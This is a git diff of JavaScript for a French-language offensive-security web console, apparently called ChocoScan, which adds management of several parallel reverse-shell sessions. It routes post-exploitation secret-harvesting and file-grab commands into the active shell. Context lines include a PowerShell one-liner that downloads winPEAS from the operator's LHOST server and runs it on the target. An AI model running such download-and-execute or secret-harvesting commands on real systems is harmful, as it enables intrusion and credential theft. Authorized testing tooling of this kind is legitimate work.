@@ -128,7 +128,9 @@ async function openWorkspace(name) {
   S.ws = name; localStorage.setItem("chocows", name); S.osintDefaults = null;   // valeurs OSINT de la cible précédente
   S.job = null; consoleReset(); $("#console").textContent = ""; $("#flt-count").textContent = ""; $("#console-title").textContent = "Sélectionne un job";
   $("#stdin-form").hidden = true; $("#shell-tools").hidden = true; $("#console-stop").hidden = true;
+  SH.list = []; SH.active = ""; SH.alive = 0; $("#shells").hidden = true;
   await Promise.all([refreshState(), refreshJobs(), refreshRuns()]);
+  await refreshShells();
 }
 
 async function refreshRuns() {
@@ -1089,6 +1091,7 @@ async function setMode(mode) {
 async function refreshJobs() {
   S.jobs = await api(`/api/workspaces/${S.ws}/jobs`);
   renderJobs();
+  if (S.jobs.some((j) => SHELL_TOOLS.has(j.tool))) await refreshShells();
 }
 
 function newWorkspaceDialog(prefill) {
@@ -2811,13 +2814,105 @@ function scheduleConsole() {
   if (!C.pending) { C.pending = true; requestAnimationFrame(renderConsole); }
 }
 
-// ── Boutons pour les shells reçus (listener, evil-winrm…) ─────────────────────
+// ── Shells reçus : plusieurs sessions en parallèle ────────────────────────────
+// Chaque job de shell (listener, evil-winrm) est une session nommable. Une seule
+// est « active » : c'est elle que visent les boutons « Lancer » des panneaux
+// (secrets post-exploit, rapatriement de fichier). Quand un shell tombe, le
+// serveur bascule l'active sur une session encore en vie.
 const SHELL_TOOLS = new Set(["listener", "evil-winrm"]);
-const SH = { os: localStorage.getItem("chocoshellos") || "linux" };
+const SH = { list: [], active: "", alive: 0, port: 0 };
+
+const shellOf = (id) => SH.list.find((s) => s.id === id) || null;
+const activeShell = () => { const s = shellOf(SH.active); return s && s.alive ? s : null; };
+const viewedShell = () => { const s = shellOf(S.job); return s && s.alive ? s : null; };
+const shellOs = () => (viewedShell() || activeShell() || { os: localStorage.getItem("chocoshellos") || "linux" }).os;
+
+function applyShells(view) {
+  SH.list = view.sessions || []; SH.active = view.active || "";
+  SH.alive = view.alive || 0; SH.port = view.next_port || 0;
+  renderShells();
+  // Panneaux ouverts (secrets, butin) : leur bouton « Lancer » apparaît dès qu'un
+  // shell arrive et disparaît quand le dernier tombe. Les blocs retirés du DOM
+  // sont oubliés au passage.
+  SH.hooks = (SH.hooks || []).filter((x) => x.el.isConnected);
+  for (const x of SH.hooks) { try { x.fn(); } catch { /* un panneau ne doit pas bloquer les autres */ } }
+}
+
+function onShells(el, fn) { (SH.hooks = SH.hooks || []).push({ el, fn }); }
+
+async function refreshShells() {
+  if (!S.ws) return;
+  try { applyShells(await api(`/api/workspaces/${S.ws}/shells`)); }
+  catch { applyShells({ sessions: [], active: "", alive: 0 }); }
+}
 
 function sendStdin(data) {
   if (!S.job) return;
   sock.send(JSON.stringify({ type: "stdin", job: S.job, data }));
+}
+
+// Envoie dans la session **active**, même si la console regarde un autre job.
+function sendToShell(data) {
+  const s = activeShell();
+  if (!s) { toast("Aucun shell en vie : lance un listener et attends la connexion", true); return null; }
+  sock.send(JSON.stringify({ type: "stdin", job: s.id, data }));
+  return s;
+}
+
+async function selectShell(id) {
+  const s = shellOf(id);
+  if (s && s.alive && id !== SH.active) {
+    try { applyShells(await api(`/api/workspaces/${S.ws}/shells/active`, { method: "POST", body: { job: id } })); }
+    catch (e) { toast(e.message, true); }
+  }
+  await selectJob(id);
+  renderShells();
+}
+
+async function renameShell(s) {
+  const name = prompt("Nom de cette session (vide : nom automatique)", s.named ? s.name : "");
+  if (name === null) return;
+  try { applyShells(await api(`/api/workspaces/${S.ws}/shells/name`, { method: "POST", body: { job: s.id, name } })); }
+  catch (e) { toast(e.message, true); }
+}
+
+async function setShellOs(s, os) {
+  localStorage.setItem("chocoshellos", os);
+  try { applyShells(await api(`/api/workspaces/${S.ws}/shells/os`, { method: "POST", body: { job: s.id, os } })); }
+  catch (e) { toast(e.message, true); }
+  renderShellTools(S.jobs.find((j) => j.id === S.job));
+}
+
+function newListener() {
+  const tool = S.reg.tools.find((t) => t.id === "listener");
+  if (!tool) return toast("Outil « listener » introuvable", true);
+  // Port déjà pris par un listener en écoute : on propose le suivant (4445, 4446…)
+  runDialog(tool, SH.port ? { lport: String(SH.port) } : {});
+}
+
+function renderShells() {
+  const box = $("#shells");
+  box.hidden = !SH.list.length;
+  if (!SH.list.length) { box.replaceChildren(); return; }
+  const cur = shellOf(S.job);
+  const chips = SH.list.map((s) => h("button", { type: "button",
+    class: `shell-chip${s.id === S.job ? " viewed" : ""}${s.alive ? "" : " dead"}${s.active ? " target" : ""}`,
+    title: `${s.alive ? "Shell en vie" : "Shell terminé (" + s.status + ")"} · ${s.tool_name}`
+      + `${s.port ? " · port " + s.port : ""}${s.host ? " · " + s.host : ""}`
+      + `${s.active ? "\nCible des boutons « Lancer »" : ""}\n${s.command}`,
+    onclick: () => selectShell(s.id) },
+    h("span", { class: "dot" }), s.name, s.os === "windows" ? " 🪟" : ""));
+  const osBtn = (os, label) => h("button", { type: "button", class: `seg-btn${cur && cur.os === os ? " active ctf" : ""}`,
+    onclick: () => setShellOs(cur, os) }, label);
+  box.replaceChildren(
+    h("span", { class: "muted small" }, `Shells (${SH.alive} en vie)`),
+    ...chips,
+    h("button", { type: "button", class: "ghost small", title: "Nouveau listener (port libre proposé) : un shell de plus, en parallèle",
+      onclick: newListener }, "+ Shell"),
+    cur ? h("button", { type: "button", class: "ghost small", title: "Nommer cette session (« conteneur web », « DC01 »)",
+      onclick: () => renameShell(cur) }, "✏️ Nommer") : null,
+    cur ? h("span", { class: "seg" }, osBtn("linux", "Linux"), osBtn("windows", "Windows")) : null,
+    h("span", { class: "muted small" }, activeShell() ? `« Lancer » → ${activeShell().name}` : "aucun shell en vie"));
 }
 
 function consoleSize() {
@@ -2832,7 +2927,7 @@ function shellCommands() {
   const lh = S.state.lhost || S.lhost || "LHOST", port = S.reg.defaults.http_port || "8000";
   const base = `http://${lh}:${port}`;
   const { rows, cols } = consoleSize();
-  if (SH.os === "windows") return [
+  if (shellOs() === "windows") return [
     ["Qui suis-je", "whoami /all & hostname & ipconfig", "Utilisateur, privilèges (SeImpersonate…), réseau"],
     ["PowerShell", "powershell -nop -ep bypass", "Passer de cmd à PowerShell"],
     ["winPEAS", `powershell -c "iwr ${base}/winPEASx64.exe -OutFile $env:TEMP\\wp.exe; & $env:TEMP\\wp.exe"`,
@@ -2865,11 +2960,9 @@ function renderShellTools(job) {
   const show = !!job && job.status === "running" && SHELL_TOOLS.has(job.tool);
   box.hidden = !show;
   if (!show) return;
-  if (job.tool === "evil-winrm") SH.os = "windows";
-  const osBtn = (os, label) => h("button", { type: "button", class: `seg-btn${SH.os === os ? " active ctf" : ""}`,
-    onclick: () => { SH.os = os; localStorage.setItem("chocoshellos", os); renderShellTools(job); } }, label);
+  // Le choix Linux / Windows appartient à la session (barre « Shells » au-dessus) :
+  // deux shells ouverts peuvent viser deux OS différents.
   box.replaceChildren(
-    h("div", { class: "seg" }, osBtn("linux", "Linux"), osBtn("windows", "Windows")),
     ...shellCommands().map(([label, cmd, why]) => h("button", { type: "button", class: "ghost small", title: `${why}\n\n${cmd === "\x03" ? "Ctrl-C" : cmd}`,
       onclick: () => { sendStdin(cmd === "\x03" ? "\x03" : cmd + "\n"); $("#stdin").focus(); } }, label)));
 }
@@ -2882,6 +2975,7 @@ async function selectJob(id) {
   $("#stdin-form").hidden = !running; $("#console-stop").hidden = !running;
   $("#console-ai").hidden = $("#console-triage").hidden = !aiOn();
   renderShellTools(job);
+  renderShells();
   C.imp = jobImportant(job);
   try { consoleReset(await api(`/api/workspaces/${S.ws}/jobs/${id}/log`)); }
   catch { consoleReset(); }
@@ -2914,6 +3008,9 @@ function connect() {
         $("#stdin-form").hidden = !running; $("#console-stop").hidden = !running;
         renderShellTools(msg.job);
       }
+      // Shell reçu ou shell perdu : la barre des sessions et la cible des
+      // boutons « Lancer » suivent (le serveur bascule sur une session en vie).
+      if (SHELL_TOOLS.has(msg.job.tool)) refreshShells();
     } else if (msg.type === "playbook" && msg.run.workspace === S.ws) {
       const wasRunning = !!running();
       upsertRun(msg.run);
@@ -3316,8 +3413,14 @@ function revshellBlock() {
   };
   lhost.oninput = lport.oninput = () => { clearTimeout(gen._t); gen._t = setTimeout(gen, 300); };
   gen();
+  // Ports des listeners qui attendent déjà : pratique quand plusieurs shells tournent
+  const live = SH.list.filter((x) => x.alive && x.port);
   return h("div", { class: "panel" }, h("h3", {}, "Reverse shells"),
-    h("div", { class: "row left" }, h("label", {}, "LHOST", lhost), h("label", {}, "LPORT", lport)), list);
+    h("div", { class: "row left" }, h("label", {}, "LHOST", lhost), h("label", {}, "LPORT", lport)),
+    live.length ? h("p", { class: "hint small" },
+      `Listeners en écoute : ${live.map((x) => `${x.name} (port ${x.port})`).join(", ")}. `
+      + "Chaque shell reçu devient une session à part dans la console.") : null,
+    list);
 }
 
 // ── Post-exploit : secrets de l'environnement du process compromis ────────────
@@ -3325,13 +3428,14 @@ const PE = { os: localStorage.getItem("chocopeos") || "linux" };
 
 function secretsBlock() {
   const cmds = h("div");
-  const shellLive = () => { const j = S.jobs.find((x) => x.id === S.job); return j && j.status === "running" && SHELL_TOOLS.has(j.tool); };
+  const shellLive = () => !!activeShell();      // session active (pas forcément celle affichée)
   const loadCmds = async () => {
     try {
       const { commands } = await api(`/api/postexploit/commands?os=${encodeURIComponent(PE.os)}`);
       cmds.replaceChildren(...commands.map((c) => h("div", { class: "shell" },
         h("div", { class: "card-head" }, h("strong", {}, c.label),
-          shellLive() ? h("button", { class: "small", title: "Envoyer dans le shell reçu", onclick: () => { sendStdin(c.cmd + "\n"); toast("Envoyé dans le shell"); } }, "Lancer") : null,
+          shellLive() ? h("button", { class: "small", title: `Envoyer dans le shell actif (${activeShell().name})`,
+            onclick: () => { const t = sendToShell(c.cmd + "\n"); if (t) toast(`Envoyé dans « ${t.name} »`); } }, "Lancer") : null,
           h("button", { class: "small ghost", onclick: () => copy(c.cmd) }, "Copier")),
         h("p", { class: "muted small" }, c.why),
         h("pre", { class: "preview" }, c.cmd))));
@@ -3340,6 +3444,7 @@ function secretsBlock() {
   const osBtn = (os, label) => h("button", { type: "button", class: `seg-btn${PE.os === os ? " active ctf" : ""}`,
     onclick: () => { PE.os = os; localStorage.setItem("chocopeos", os); loadCmds(); } }, label);
   loadCmds();
+  onShells(cmds, loadCmds);
 
   // Analyse d'une sortie collée : extrait les secrets probables, masqués, enregistrables
   const input = h("textarea", { rows: 6, placeholder: "Colle ici la sortie de « env », un .env, un dump SQLite… ChocoScan en extrait les secrets." });
@@ -3360,7 +3465,7 @@ function secretsBlock() {
   };
 
   return h("div", { class: "panel" }, h("h3", {}, "Secrets de l'environnement"),
-    h("p", { class: "hint small" }, "Après un shell : lis l'environnement du process, les fichiers de config (.env, config.php…) et les bases SQLite (type langflow.db). Les commandes ne font que lire. « Lancer » les envoie dans le shell reçu sélectionné dans la console."),
+    h("p", { class: "hint small" }, "Après un shell : lis l'environnement du process, les fichiers de config (.env, config.php…) et les bases SQLite (type langflow.db). Les commandes ne font que lire. « Lancer » les envoie dans le shell actif (barre « Shells » de la console, un clic pour changer de session)."),
     h("div", { class: "seg" }, osBtn("linux", "Linux"), osBtn("windows", "Windows")),
     cmds,
     h("h4", {}, "Analyser une sortie"),
@@ -3373,7 +3478,7 @@ function secretsBlock() {
 function consoleText() { return allLines().map((l) => l.plain).join("\n"); }
 
 function lootBlock() {
-  const shellLive = () => { const j = S.jobs.find((x) => x.id === S.job); return j && j.status === "running" && SHELL_TOOLS.has(j.tool); };
+  const shellLive = () => !!activeShell();      // session active (pas forcément celle affichée)
   const path = h("input", { placeholder: "/var/www/app/langflow.db", class: "grow" });
   const cmdBox = h("div");
   const gen = async () => {
@@ -3382,12 +3487,14 @@ function lootBlock() {
       const g = await api(`/api/postexploit/grab-command?path=${encodeURIComponent(path.value)}&os=${encodeURIComponent(PE.os)}`);
       cmdBox.replaceChildren(h("div", { class: "shell" },
         h("div", { class: "card-head" }, h("strong", {}, g.name),
-          shellLive() ? h("button", { class: "small", title: "Envoyer dans le shell reçu", onclick: () => { sendStdin(g.cmd + "\n"); toast("Envoyé — attends le bloc puis « Récupérer »"); } }, "Lancer") : null,
+          shellLive() ? h("button", { class: "small", title: `Envoyer dans le shell actif (${activeShell().name})`,
+            onclick: () => { const t = sendToShell(g.cmd + "\n"); if (t) { selectShell(t.id); toast(`Envoyé dans « ${t.name} » — attends le bloc puis « Récupérer »`); } } }, "Lancer") : null,
           h("button", { class: "small ghost", onclick: () => copy(g.cmd) }, "Copier")),
         h("pre", { class: "preview" }, g.cmd)));
     } catch (e) { cmdBox.replaceChildren(h("p", { class: "error" }, e.message)); }
   };
   path.oninput = () => { clearTimeout(path._t); path._t = setTimeout(gen, 300); };
+  onShells(cmdBox, () => { if (path.value.trim()) gen(); });
 
   const result = h("div");
   const list = h("div");
